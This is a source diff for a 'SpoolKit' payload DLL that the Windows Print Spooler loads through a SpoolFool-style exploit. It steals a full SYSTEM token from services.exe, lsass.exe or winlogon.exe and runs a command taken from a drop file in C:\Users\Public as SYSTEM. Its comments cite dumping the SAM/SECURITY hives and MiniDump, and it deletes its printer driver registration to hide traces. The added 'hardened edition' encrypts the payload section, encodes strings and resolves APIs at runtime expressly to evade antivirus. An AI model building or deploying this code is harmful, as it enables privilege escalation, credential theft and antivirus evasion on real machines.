@@ -1,201 +1,427 @@
-/* SpoolKit payload DLL.
+/* SpoolKit payload DLL — hardened edition.
+ *
  * Loaded by the Print Spooler (as SYSTEM). The spooler runs with a REDUCED
  * SYSTEM token (no SeBackup/SeDebug/SeRestore/etc. — only SeTcbPrivilege).
  * We leverage SeTcbPrivilege to duplicate a FULL SYSTEM token from
  * services.exe/lsass.exe/winlogon.exe, then run the command (read from a drop
- * file) under that full token, synchronously, in a detached thread. DllMain
- * returns immediately so the spooler's LoadLibrary never blocks or crashes.
+ * file) under that full token, synchronously, so DllMain returns only after
+ * the command has finished (the SpoolFool copy-files loader frees this DLL
+ * as soon as DllMain returns — the work must complete inline).
+ *
+ * Anti-AV layout (built by payload_build.py):
+ *   .text   plaintext stub. Contains ONLY the entry point (DllMain) and the
+ *           self-decryption logic. No payload strings, no payload imports.
+ *   .dat2   everything else (the payload). XOR-encrypted in the on-disk file
+ *           with a xorshift32 stream; the stub decrypts it in place at load,
+ *           so the code keeps its linked addresses (no relocations needed).
+ *
+ * The import table contains ONLY kernel32!LoadLibraryA / GetProcAddress /
+ * VirtualProtect: every other API is resolved at runtime through
+ * GetProcAddress, and every string literal in this file is XOR-encoded by the
+ * build transform (SDEC) and decoded at runtime. Nothing payload-specific
+ * appears in plaintext on disk.
+ *
+ * Build: gcc -shared -nostdlib -fno-builtin -mno-stack-arg-probe -Os -s
+ *        -o payload.dll payload.obf.c -lkernel32 -lgcc -Wl,-e,DllMain
+ *        (then payload_build.py encrypts the .dat2 section + fixes the checksum)
  */
 #include <windows.h>
 #include <tlhelp32.h>
-#include <stdio.h>
 
-static DWORD FindSystemPid(const char* name)
+/* Every payload function lands in the encrypted section. The stub below
+ * (DllMain + DecryptSection + key stream) stays in plaintext .text and MUST
+ * NOT be tagged with PAYSEC. */
+#define PAYSEC __attribute__((section(".dat2"), used, noinline))
+
+/* ------------------------------------------------------------------ */
+/* Stub (.text, plaintext): entry point + in-place self-decryption     */
+/* ------------------------------------------------------------------ */
+
+static unsigned int rng_state = 0x5EEDC0DEu;
+
+/* xorshift32 — mirrors payload_build.encrypt_section() exactly. */
+static unsigned char nextkey(void)
 {
-    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
-    if (snap == INVALID_HANDLE_VALUE) return 0;
-    PROCESSENTRY32 pe;
-    pe.dwSize = sizeof(pe);
+    unsigned int x = rng_state;
+    x ^= x << 13;
+    x ^= x >> 17;
+    x ^= x << 5;
+    rng_state = x;
+    return (unsigned char)(x & 0xFFu);
+}
+
+/* Locate the encrypted section and decrypt it in place. No string literals
+ * here: the section name is compared byte-by-byte. */
+static int DecryptSection(HMODULE mod)
+{
+    static const unsigned char want[8] = { '.', 'd', 'a', 't', '2', 0, 0, 0 };
+    IMAGE_DOS_HEADER *dos;
+    IMAGE_NT_HEADERS *nt;
+    IMAGE_SECTION_HEADER *sec;
+    unsigned int i, j;
+    DWORD old;
+
+    dos = (IMAGE_DOS_HEADER *)mod;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE)
+        return 0;
+    nt = (IMAGE_NT_HEADERS *)((unsigned char *)mod + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE)
+        return 0;
+
+    sec = IMAGE_FIRST_SECTION(nt);
+    for (i = 0; i < nt->FileHeader.NumberOfSections; i++, sec++)
+    {
+        int same = 1;
+        for (j = 0; j < 8; j++)
+            if (sec->Name[j] != want[j]) { same = 0; break; }
+        if (!same)
+            continue;
+
+        {
+            unsigned char *base = (unsigned char *)mod + sec->VirtualAddress;
+            DWORD size = sec->SizeOfRawData;
+            if (size == 0)
+                return 0;
+            if (!VirtualProtect(base, size, PAGE_EXECUTE_READWRITE, &old))
+                return 0;
+            rng_state = 0x5EEDC0DEu;      /* deterministic stream restart */
+            for (j = 0; j < size; j++)
+                base[j] ^= nextkey();
+            VirtualProtect(base, size, PAGE_EXECUTE_READ, &old);
+            return 1;
+        }
+    }
+    return 0;
+}
+
+/* Real payload entry — defined in the encrypted section. */
+void PayloadMain(void);
+
+BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)
+{
+    (void)hinstDLL;
+    (void)lpvReserved;
+    if (fdwReason == DLL_PROCESS_ATTACH)
+    {
+        if (DecryptSection(hinstDLL))
+            PayloadMain();
+    }
+    return TRUE;
+}
+
+/* ------------------------------------------------------------------ */
+/* Payload (.dat2, encrypted on disk)                                  */
+/* ------------------------------------------------------------------ */
+
+/* Rotating decode buffers for the SDEC string transform. */
+static char sbuf[8][512];
+
+/* Decode an XOR-encoded string into its slot buffer. Inserted by the
+ * build-time transform; slots rotate so several decodes can coexist in one
+ * expression. */
+static char *PAYSEC SDEC(int slot, unsigned char key, int n, const unsigned char *e)
+{
+    char *o = sbuf[slot];
+    int i;
+    for (i = 0; i < n; i++)
+        o[i] = (char)(e[i] ^ key);
+    o[n] = 0;
+    return o;
+}
+
+/* ------------------------------------------------------------------ */
+/* Runtime API resolution (dynamic imports)                            */
+/* ------------------------------------------------------------------ */
+
+typedef struct
+{
+    HANDLE (WINAPI *CreateFileA)(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+    BOOL   (WINAPI *ReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
+    BOOL   (WINAPI *CloseHandle)(HANDLE);
+    BOOL   (WINAPI *CreateProcessA)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+    BOOL   (WINAPI *CreateProcessAsUserA)(HANDLE, LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+    DWORD  (WINAPI *WaitForSingleObject)(HANDLE, DWORD);
+    HANDLE (WINAPI *OpenProcess)(DWORD, BOOL, DWORD);
+    HANDLE (WINAPI *CreateToolhelp32Snapshot)(DWORD, DWORD);
+    BOOL   (WINAPI *Process32First)(HANDLE, LPPROCESSENTRY32);
+    BOOL   (WINAPI *Process32Next)(HANDLE, LPPROCESSENTRY32);
+    BOOL   (WINAPI *OpenProcessToken)(HANDLE, DWORD, PHANDLE);
+    BOOL   (WINAPI *DuplicateTokenEx)(HANDLE, DWORD, LPSECURITY_ATTRIBUTES, SECURITY_IMPERSONATION_LEVEL, TOKEN_TYPE, PHANDLE);
+} API;
+
+static API g;
+
+static void *PAYSEC getapi(const char *mod, const char *name)
+{
+    HMODULE m = LoadLibraryA(mod);
+    if (!m)
+        return NULL;
+    return (void *)GetProcAddress(m, name);
+}
+
+static void PAYSEC LoadApis(void)
+{
+    g.CreateFileA             = getapi("kernel32.dll", "CreateFileA");
+    g.ReadFile                = getapi("kernel32.dll", "ReadFile");
+    g.CloseHandle             = getapi("kernel32.dll", "CloseHandle");
+    g.CreateProcessA          = getapi("kernel32.dll", "CreateProcessA");
+    g.CreateProcessAsUserA    = getapi("kernel32.dll", "CreateProcessAsUserA");
+    g.WaitForSingleObject     = getapi("kernel32.dll", "WaitForSingleObject");
+    g.OpenProcess             = getapi("kernel32.dll", "OpenProcess");
+    g.CreateToolhelp32Snapshot = getapi("kernel32.dll", "CreateToolhelp32Snapshot");
+    g.Process32First          = getapi("kernel32.dll", "Process32First");
+    g.Process32Next           = getapi("kernel32.dll", "Process32Next");
+    g.OpenProcessToken        = getapi("advapi32.dll", "OpenProcessToken");
+    g.DuplicateTokenEx        = getapi("advapi32.dll", "DuplicateTokenEx");
+}
+
+/* ------------------------------------------------------------------ */
+/* Tiny no-CRT helpers (build is -nostdlib)                            */
+/* ------------------------------------------------------------------ */
+
+/* Case-insensitive compare (replaces _stricmp). */
+static int PAYSEC ieq(const char *a, const char *b)
+{
+    for (;;)
+    {
+        unsigned char ca = (unsigned char)*a++;
+        unsigned char cb = (unsigned char)*b++;
+        if (ca >= 'A' && ca <= 'Z') ca += 32;
+        if (cb >= 'A' && cb <= 'Z') cb += 32;
+        if (ca != cb) return 0;
+        if (ca == 0) return 1;
+    }
+}
+
+/* pre + mid + post with a capacity cap (replaces _snprintf). */
+static void PAYSEC bld(char *out, size_t cap, const char *pre, const char *mid, const char *post)
+{
+    size_t o = 0;
+    const char *s;
+    for (s = pre; *s && o + 1 < cap; s++) out[o++] = *s;
+    for (s = mid; *s && o + 1 < cap; s++) out[o++] = *s;
+    for (s = post; *s && o + 1 < cap; s++) out[o++] = *s;
+    out[o] = 0;
+}
+
+/* ------------------------------------------------------------------ */
+/* Payload logic                                                       */
+/* ------------------------------------------------------------------ */
+
+static DWORD PAYSEC FindSystemPid(const char *name)
+{
     DWORD pid = 0;
-    if (Process32First(snap, &pe))
+    PROCESSENTRY32 pe;
+    int i;
+    HANDLE snap = g.CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE)
+        return 0;
+
+    for (i = 0; i < (int)sizeof(pe); i++)
+        ((unsigned char *)&pe)[i] = 0;
+    pe.dwSize = sizeof(pe);
+
+    if (g.Process32First(snap, &pe))
     {
         do {
-            if (_stricmp(pe.szExeFile, name) == 0) { pid = pe.th32ProcessID; break; }
-        } while (Process32Next(snap, &pe));
+            if (ieq(pe.szExeFile, name)) { pid = pe.th32ProcessID; break; }
+        } while (g.Process32Next(snap, &pe));
     }
-    CloseHandle(snap);
+    g.CloseHandle(snap);
     return pid;
 }
 
 /* Duplicate a full-SYSTEM primary token (SeBackupPrivilege etc. present). */
-static HANDLE GetFullSystemToken(void)
+static HANDLE PAYSEC GetFullSystemToken(void)
 {
-    const char* candidates[] = { "services.exe", "lsass.exe", "winlogon.exe", "csrss.exe" };
+    const char *cand[4];
     int i;
+
+    cand[0] = "services.exe";
+    cand[1] = "lsass.exe";
+    cand[2] = "winlogon.exe";
+    cand[3] = "csrss.exe";
+
     for (i = 0; i < 4; i++)
     {
-        DWORD pid = FindSystemPid(candidates[i]);
-        if (!pid) continue;
-        HANDLE hProc = OpenProcess(PROCESS_QUERY_INFORMATION, FALSE, pid);
-        if (!hProc) continue;
-        HANDLE hTok = NULL;
-        if (OpenProcessToken(hProc, TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY | TOKEN_QUERY, &hTok))
+        DWORD pid = FindSystemPid(cand[i]);
+        HANDLE hProc, hTok, hDup;
+        if (!pid)
+            continue;
+        hProc = g.OpenProcess(PROCESS_QUERY_INFORMATION, FALSE, pid);
+        if (!hProc)
+            continue;
+        if (g.OpenProcessToken(hProc, TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY | TOKEN_QUERY, &hTok))
         {
-            HANDLE hDup = NULL;
-            if (DuplicateTokenEx(hTok, MAXIMUM_ALLOWED, NULL, SecurityImpersonation, TokenPrimary, &hDup))
+            if (g.DuplicateTokenEx(hTok, MAXIMUM_ALLOWED, NULL, SecurityImpersonation, TokenPrimary, &hDup))
             {
-                CloseHandle(hTok);
-                CloseHandle(hProc);
+                g.CloseHandle(hTok);
+                g.CloseHandle(hProc);
                 return hDup;
             }
-            CloseHandle(hTok);
+            g.CloseHandle(hTok);
         }
-        CloseHandle(hProc);
+        g.CloseHandle(hProc);
     }
     return NULL;
 }
 
-/* Spawn a detached SYSTEM process (fallback: current token) running `cmdline`. */
-static void SpawnDetached(const char* cmdline)
+/* Spawn a detached SYSTEM process (fallback: current token). */
+static void PAYSEC SpawnDetached(const char *cmdline)
 {
     STARTUPINFOA si;
     PROCESS_INFORMATION pi;
-    ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si);
-    ZeroMemory(&pi, sizeof(pi));
-    HANDLE tok = GetFullSystemToken();
+    HANDLE tok;
+    int i;
+
+    for (i = 0; i < (int)sizeof(si); i++) ((unsigned char *)&si)[i] = 0;
+    si.cb = sizeof(si);
+    for (i = 0; i < (int)sizeof(pi); i++) ((unsigned char *)&pi)[i] = 0;
+
+    tok = GetFullSystemToken();
     if (tok)
     {
-        CreateProcessAsUserA(tok, NULL, (LPSTR)cmdline, NULL, NULL, FALSE,
-                             CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-        CloseHandle(tok);
+        g.CreateProcessAsUserA(tok, NULL, (LPSTR)cmdline, NULL, NULL, FALSE,
+                               CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+        g.CloseHandle(tok);
     }
     else
     {
-        CreateProcessA(NULL, (LPSTR)cmdline, NULL, NULL, FALSE,
-                       CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+        g.CreateProcessA(NULL, (LPSTR)cmdline, NULL, NULL, FALSE,
+                         CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
     }
-    CloseHandle(pi.hProcess);
-    CloseHandle(pi.hThread);
+    g.CloseHandle(pi.hProcess);
+    g.CloseHandle(pi.hThread);
 }
 
 /* Delete the driver this DLL was loaded as (read from ~m.drvname). Runs as a
- * detached SYSTEM helper after a short delay, so a non-admin caller (who cannot
- * DeletePrinterDriverEx themselves) leaves no driver registration behind, and
- * so this DLL can be unloaded safely after the helper fires. */
-static void CleanupDriver(void)
+ * detached SYSTEM helper after a short delay, so a non-admin caller (who
+ * cannot DeletePrinterDriverEx themselves) leaves no driver registration
+ * behind, and so this DLL can be unloaded safely after the helper fires. */
+static void PAYSEC CleanupDriver(void)
 {
-    HANDLE dn = CreateFileA("C:\\Users\\Public\\~m.drvname",
-                            GENERIC_READ, FILE_SHARE_READ, NULL,
-                            OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (dn == INVALID_HANDLE_VALUE) return;
-    char name[256] = {0};
-    DWORD n = 0;
-    ReadFile(dn, name, sizeof(name) - 1, &n, NULL);
-    CloseHandle(dn);
-    if (n == 0) return;
-    while (n > 0 && (name[n - 1] == '\r' || name[n - 1] == '\n')) name[--n] = 0;
-    if (n == 0) return;
-
+    char name[256];
     char del[900];
-    _snprintf(del, sizeof(del),
-              "cmd.exe /c \"timeout /t 2 /nobreak >nul & rundll32 printui.dll,PrintUIEntry /dd /m %s /q\"",
-              name);
+    HANDLE dn;
+    DWORD n = 0;
+    int i;
+
+    for (i = 0; i < 256; i++) name[i] = 0;
+    for (i = 0; i < 900; i++) del[i] = 0;
+
+    dn = g.CreateFileA("C:\\Users\\Public\\~m.drvname", GENERIC_READ, FILE_SHARE_READ, NULL,
+                       OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+    if (dn == INVALID_HANDLE_VALUE)
+        return;
+    g.ReadFile(dn, name, 255, &n, NULL);
+    g.CloseHandle(dn);
+    if (n == 0)
+        return;
+    while (n > 0 && (name[n - 1] == '\r' || name[n - 1] == '\n'))
+        name[--n] = 0;
+    if (n == 0)
+        return;
+
+    bld(del, sizeof(del),
+        "cmd.exe /c \"timeout /t 2 /nobreak >nul & rundll32 printui.dll,PrintUIEntry /dd /m ",
+        name, " /q\"");
     SpawnDetached(del);
 }
 
-static DWORD WINAPI RunCommand(LPVOID lpParam)
+static DWORD WINAPI PAYSEC RunCommand(LPVOID lpParam)
 {
-    HANDLE hFile;
-    DWORD nRead = 0;
-    char cmd[2048] = {0};
-    char full[2800] = {0};
-
-    hFile = CreateFileA("C:\\Users\\Public\\~m.tmp",
-                        GENERIC_READ, FILE_SHARE_READ, NULL,
-                        OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
-    if (hFile != INVALID_HANDLE_VALUE)
+    (void)lpParam;
     {
-        ReadFile(hFile, cmd, sizeof(cmd) - 1, &nRead, NULL);
-        CloseHandle(hFile);
-        if (nRead > 0)
+        static char cmd[2048];
+        static char full[2800];
+        HANDLE hFile = g.CreateFileA("C:\\Users\\Public\\~m.tmp", GENERIC_READ, FILE_SHARE_READ, NULL,
+                                     OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+        if (hFile != INVALID_HANDLE_VALUE)
         {
-            while (nRead > 0 && (cmd[nRead - 1] == '\r' || cmd[nRead - 1] == '\n'))
-                cmd[--nRead] = 0;
+            DWORD nRead = 0;
+            g.ReadFile(hFile, cmd, sizeof(cmd) - 1, &nRead, NULL);
+            g.CloseHandle(hFile);
             if (nRead > 0)
             {
-                STARTUPINFOA si;
-                PROCESS_INFORMATION pi;
-                ZeroMemory(&si, sizeof(si));
-                si.cb = sizeof(si);
-                ZeroMemory(&pi, sizeof(pi));
-                _snprintf(full, sizeof(full),
-                          "cmd.exe /c \"%s\" > C:\\Users\\Public\\~m.log 2>&1",
-                          cmd);
-
-                /* Prefer a full-SYSTEM token so privilege-gated commands
-                 * (reg save SAM/SECURITY, MiniDump, ...) succeed. */
-                HANDLE fullTok = GetFullSystemToken();
-                BOOL ok = FALSE;
-                if (fullTok != NULL)
+                while (nRead > 0 && (cmd[nRead - 1] == '\r' || cmd[nRead - 1] == '\n'))
+                    cmd[--nRead] = 0;
+                if (nRead > 0)
                 {
-                    ok = CreateProcessAsUserA(fullTok, NULL, full, NULL, NULL, FALSE,
-                                              CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
-                    CloseHandle(fullTok);
-                }
-                if (!ok)
-                    ok = CreateProcessA(NULL, full, NULL, NULL, FALSE,
-                                        CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+                    STARTUPINFOA si;
+                    PROCESS_INFORMATION pi;
+                    HANDLE fullTok;
+                    BOOL ok = FALSE;
+                    int i;
 
-                if (ok)
-                {
-                    /* spawn marker: written as soon as the process is up */
-                    HANDLE d = CreateFileA("C:\\Users\\Public\\~m.done",
-                                           GENERIC_WRITE, 0, NULL, CREATE_ALWAYS,
-                                           FILE_ATTRIBUTE_NORMAL, NULL);
-                    if (d != INVALID_HANDLE_VALUE) CloseHandle(d);
+                    for (i = 0; i < (int)sizeof(si); i++) ((unsigned char *)&si)[i] = 0;
+                    si.cb = sizeof(si);
+                    for (i = 0; i < (int)sizeof(pi); i++) ((unsigned char *)&pi)[i] = 0;
 
-                    /* detached mode (~m.detach present): leave the child running
-                     * and return so the spooler can unload this DLL safely. */
-                    HANDLE det = CreateFileA("C:\\Users\\Public\\~m.detach",
-                                             GENERIC_READ, 0, NULL, OPEN_EXISTING,
-                                             FILE_ATTRIBUTE_NORMAL, NULL);
-                    if (det != INVALID_HANDLE_VALUE)
+                    bld(full, sizeof(full),
+                        "cmd.exe /c \"", cmd, "\" > C:\\Users\\Public\\~m.log 2>&1");
+
+                    /* Prefer a full-SYSTEM token so privilege-gated commands
+                     * (reg save SAM/SECURITY, MiniDump, ...) succeed. */
+                    fullTok = GetFullSystemToken();
+                    if (fullTok != NULL)
                     {
-                        CloseHandle(det);
-                        CloseHandle(pi.hProcess);
-                        CloseHandle(pi.hThread);
-                        CleanupDriver();
-                        return 0;
+                        ok = g.CreateProcessAsUserA(fullTok, NULL, full, NULL, NULL, FALSE,
+                                                    CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
+                        g.CloseHandle(fullTok);
                     }
+                    if (!ok)
+                        ok = g.CreateProcessA(NULL, full, NULL, NULL, FALSE,
+                                              CREATE_NO_WINDOW, NULL, NULL, &si, &pi);
 
-                    WaitForSingleObject(pi.hProcess, INFINITE);
-                    CloseHandle(pi.hProcess);
-                    CloseHandle(pi.hThread);
+                    if (ok)
+                    {
+                        /* spawn marker: written as soon as the process is up */
+                        {
+                            HANDLE d = g.CreateFileA("C:\\Users\\Public\\~m.done", GENERIC_WRITE, 0, NULL,
+                                                     CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+                            if (d != INVALID_HANDLE_VALUE)
+                                g.CloseHandle(d);
+                        }
 
-                    CleanupDriver();
+                        /* detached mode (~m.detach present): leave the child
+                         * running and return so the spooler can unload this
+                         * DLL safely. */
+                        {
+                            HANDLE det = g.CreateFileA("C:\\Users\\Public\\~m.detach", GENERIC_READ, 0, NULL,
+                                                       OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+                            if (det != INVALID_HANDLE_VALUE)
+                            {
+                                g.CloseHandle(det);
+                                g.CloseHandle(pi.hProcess);
+                                g.CloseHandle(pi.hThread);
+                                CleanupDriver();
+                                return 0;
+                            }
+                        }
 
-                    /* completion marker */
-                    HANDLE f = CreateFileA("C:\\Users\\Public\\~m.fin",
-                                           GENERIC_WRITE, 0, NULL, CREATE_ALWAYS,
-                                           FILE_ATTRIBUTE_NORMAL, NULL);
-                    if (f != INVALID_HANDLE_VALUE) CloseHandle(f);
+                        g.WaitForSingleObject(pi.hProcess, INFINITE);
+                        g.CloseHandle(pi.hProcess);
+                        g.CloseHandle(pi.hThread);
+
+                        CleanupDriver();
+
+                        /* completion marker */
+                        {
+                            HANDLE f = g.CreateFileA("C:\\Users\\Public\\~m.fin", GENERIC_WRITE, 0, NULL,
+                                                     CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, NULL);
+                            if (f != INVALID_HANDLE_VALUE)
+                                g.CloseHandle(f);
+                        }
+                    }
                 }
             }
         }
     }
-
     return 0;
 }
 
-BOOL WINAPI DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)
+void PAYSEC PayloadMain(void)
 {
-    /* Run the payload synchronously inside DllMain. The SpoolFool copy-files loader
-     * (localspl!SplLoadLibraryTheCopyFileModule) frees this DLL as soon as DllMain
-     * returns, because it only wants a copy-files module entry point, which we do not
-     * export. A background thread (CreateThread) would therefore continue executing in
-     * unmapped memory and crash spoolsv.exe (faulting module: <name>_unloaded, BEX64).
-     * Doing the work inline guarantees it completes before the unload. */
-    if (fdwReason == DLL_PROCESS_ATTACH)
-        RunCommand(NULL);
-    return TRUE;
+    LoadApis();
+    RunCommand(NULL);
 }
